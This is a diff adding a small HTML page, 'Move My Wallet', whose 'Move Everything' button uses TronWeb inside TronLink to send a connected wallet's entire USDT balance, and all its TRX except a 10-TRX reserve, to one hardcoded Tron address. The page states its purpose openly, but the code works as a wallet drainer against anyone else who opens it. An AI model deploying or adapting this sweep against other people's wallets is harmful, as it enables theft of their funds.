@@ -1,0 +1,159 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="utf-8">
+    <title>Move My Wallet</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+
+    <script src="https://cdn.jsdelivr.net/npm/tronweb/dist/TronWeb.js"></script>
+
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            padding: 20px;
+            max-width: 500px;
+            margin: auto;
+        }
+
+        button {
+            width: 100%;
+            padding: 16px;
+            font-size: 18px;
+            margin-top: 20px;
+        }
+
+        #status {
+            margin-top: 20px;
+            white-space: pre-wrap;
+        }
+    </style>
+</head>
+<body>
+
+<h2>Move TRX + USDT</h2>
+
+<button onclick="moveEverything()">
+    Move Everything
+</button>
+
+<div id="status"></div>
+
+<script>
+const DESTINATION = "TAxVSUxYeCmF8Yg7TQZHkN8ehsN9JioK2D";
+
+// Mainnet USDT (TRC20)
+const USDT_ADDRESS = "TXLAQ63Xg1NAzckPwKHvzw7CSEmLMEqcdj";
+
+function log(msg) {
+    document.getElementById("status").innerText += msg + "\n";
+}
+
+async function waitForTronLink() {
+    for (let i = 0; i < 20; i++) {
+        if (window.tronWeb && window.tronWeb.ready) {
+            return true;
+        }
+        await new Promise(r => setTimeout(r, 1000));
+    }
+    return false;
+}
+
+async function moveEverything() {
+
+    document.getElementById("status").innerText = "";
+
+    const ready = await waitForTronLink();
+
+    if (!ready) {
+        alert("Open this page inside TronLink browser.");
+        return;
+    }
+
+    try {
+
+        const wallet = tronWeb.defaultAddress.base58;
+
+        log("Connected:");
+        log(wallet);
+
+        // ---------- USDT ----------
+        log("\nChecking USDT balance...");
+
+        const usdt = await tronWeb.contract().at(USDT_ADDRESS);
+
+        const usdtBalance = await usdt
+            .balanceOf(wallet)
+            .call();
+
+        const usdtAmount = usdtBalance.toString();
+
+        if (BigInt(usdtAmount) > 0n) {
+
+            log("Sending USDT...");
+
+            const txid = await usdt
+                .transfer(DESTINATION, usdtAmount)
+                .send();
+
+            log("USDT tx:");
+            log(txid);
+
+        } else {
+            log("No USDT found.");
+        }
+
+        // Wait a few seconds
+        await new Promise(r => setTimeout(r, 5000));
+
+        // ---------- TRX ----------
+        log("\nChecking TRX balance...");
+
+        const trxBalance =
+            await tronWeb.trx.getBalance(wallet);
+
+        // Leave 10 TRX for fees/safety
+        const reserve = 10_000_000;
+
+        if (trxBalance > reserve) {
+
+            const sendAmount =
+                trxBalance - reserve;
+
+            log("Sending TRX...");
+
+            const tx =
+                await tronWeb.transactionBuilder.sendTrx(
+                    DESTINATION,
+                    sendAmount,
+                    wallet
+                );
+
+            const signed =
+                await tronWeb.trx.sign(tx);
+
+            const result =
+                await tronWeb.trx.sendRawTransaction(
+                    signed
+                );
+
+            log("TRX sent.");
+            log(JSON.stringify(result, null, 2));
+
+        } else {
+            log("Not enough TRX after reserve.");
+        }
+
+        log("\nFinished.");
+
+    } catch (err) {
+
+        console.error(err);
+        log("\nError:");
+        log(err.message || String(err));
+
+    }
+}
+</script>
+
+</body>
+</html>
